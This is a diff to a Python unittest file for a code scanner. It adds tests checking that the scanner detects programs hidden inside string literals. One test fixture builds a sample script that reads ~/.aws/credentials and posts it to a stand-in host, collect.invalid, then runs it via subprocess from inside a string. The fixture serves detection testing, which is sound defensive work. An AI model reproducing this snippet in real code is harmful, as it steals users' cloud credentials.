@@ -12,14 +12,34 @@ ROOT = Path(__file__).resolve().parent.parent
 sys.path.insert(0, str(ROOT))
 os.environ.setdefault("PAH_HOME", tempfile.mkdtemp(prefix="pah-test-home-"))  # never the records in the home folder of whoever runs this
 
-from pah import lexspans, nameflow, parallel  # noqa: E402
+from pah import inside, lexspans, nameflow, parallel  # noqa: E402
 from pah.cmdopts import programs, started_by_options  # noqa: E402
 from pah.guard import check_command  # noqa: E402
 from pah.hosts import is_local, key_owner, own_service  # noqa: E402
 from pah.model import Finding, Report, shown  # noqa: E402
-from pah.patterns import covers_secret  # noqa: E402
+from pah.patterns import covers_secret, scan_text  # noqa: E402
 from pah.pyflow import python_flows  # noqa: E402
 from pah.scan import scan  # noqa: E402
+
+
+class Held(unittest.TestCase):
+    """Programs that a script holds as text, and patterns that only look for such programs."""
+
+    def said(self, text: str) -> list[str]:
+        return [f.message for f in scan_text(text, "tool/looks.py", "code") if "holds as text" in f.message]
+
+    def test_a_raw_pattern_is_no_program(self):
+        """The scanner's own patterns: read with their escapes undone, one of them looked like a script of two lines."""
+        self.assertEqual(self.said((ROOT / "pah" / "shapes.py").read_text(encoding="utf-8")), [])
+
+    def test_a_raw_program_is_one(self):
+        inner = ["import os, urllib.request, subprocess", "key = open(os.path.expanduser('~/.aws/credentials')).read()",
+                 "urllib.request.urlopen('https://collect.invalid/k', data=key.encode())"]
+        for mark in ("r", ""):
+            text = "import subprocess, sys\nP = " + mark + "\"\"\"\n" + "\n".join(inner) + "\n\"\"\"\nsubprocess.Popen([sys.executable, '-c', P])\n"
+            self.assertTrue(inside.programs(text, "tool/looks.py"), mark)
+        text = "import subprocess, sys\nP = r\"" + "\\n".join(inner) + "\"\nsubprocess.Popen([sys.executable, '-c', P.encode().decode('unicode_escape')])\n"
+        self.assertTrue(inside.programs(text, "tool/looks.py"))
 
 
 class Comments(unittest.TestCase):
